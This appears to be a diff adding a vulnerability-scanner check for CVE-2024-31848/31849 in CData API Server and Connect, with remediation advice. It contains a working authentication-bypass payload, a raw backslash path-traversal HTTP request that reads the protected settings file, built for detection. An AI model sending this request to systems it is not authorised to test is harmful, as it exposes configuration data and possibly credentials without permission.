@@ -1,0 +1,63 @@
+# CData API Server / Connect (Java, embedded Jetty) path traversal (Tenable TRA-2024-09, CData KB "Jetty Security
+# Notice"). Read-only: one request for the settings, one for the same settings behind /ui/..\ . tcp_connect keeps the
+# backslashes on the wire.
+uid: 2fa8af8d-9dc8-444d-b22a-efe6650d8531
+name: "CData API Server / Connect path traversal authentication bypass (CVE-2024-31848, CVE-2024-31849)"
+description: |
+  The Java editions of CData API Server (before 23.4.8844) and CData Connect (before 23.4.8846) on the embedded
+  Jetty server accept backslashes in the path, so a path that starts in the public /ui/ folder reaches pages that
+  require a session. The test first asks for the settings directly and expects the redirect to the login page, then
+  asks for them through /ui/ with a backslash traversal. The finding is raised when the second request returns the
+  settings file. Both requests only read, and the returned settings are not copied into the report.
+category: auth-bypass
+cves: [CVE-2024-31848, CVE-2024-31849]
+cvss: 9.8
+severity: critical
+confidence_base: 0.30
+tags: [cdata, jetty, path-traversal, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-31848"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2024-31849"
+  - "https://www.tenable.com/security/research/tra-2024-09"
+  - "https://www.cdata.com/kb/entries/jetty-cve-0324.rst"
+
+steps:
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /src/getSettings.rsb?@json HTTP/1.1\r\nHost: {{target_host}}:{{port}}\r\nUser-Agent: noctis\r\nReferer: {{scheme}}://{{target_host}}:{{port}}/\r\nConnection: close\r\n\r\n"
+    timeout_secs: 15
+    store_as: direct
+
+  - id: protected
+    action: script
+    store_as: gate
+    code: |
+      let b = if type_of(direct) == "map" && type_of(direct.banner) == "string" { direct.banner } else { "" };
+      ereg("^HTTP/1\\.[01] 30[1237]", b) && egrep("(?i)^location:.*/login\\.rst", b) != ""
+
+  - id: traversal
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /ui/..\\src\\getSettings.rsb?@json HTTP/1.1\r\nHost: {{target_host}}:{{port}}\r\nUser-Agent: noctis\r\nReferer: {{scheme}}://{{target_host}}:{{port}}/\r\nConnection: close\r\n\r\n"
+    condition: "gate"
+    timeout_secs: 15
+    store_as: bypass
+
+  - id: settings-returned
+    action: match
+    source: bypass.banner
+    pattern: '(?is)^HTTP/1\.[01] 200.*content-disposition:[^\n]*filename="?GetSettings\.json'
+    condition: "gate"
+    on_match:
+      stop: true
+      finding:
+        title: "CData settings read without authentication through a path traversal"
+        description: "The settings are refused on their direct address and returned through /ui/ with a backslash traversal."
+        remediation: "Upgrade CData API Server to 23.4.8844 or later, or CData Connect to 23.4.8846 or later."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET /src/getSettings.rsb redirects to login.rst; GET /ui/..\\src\\getSettings.rsb returns GetSettings.json"
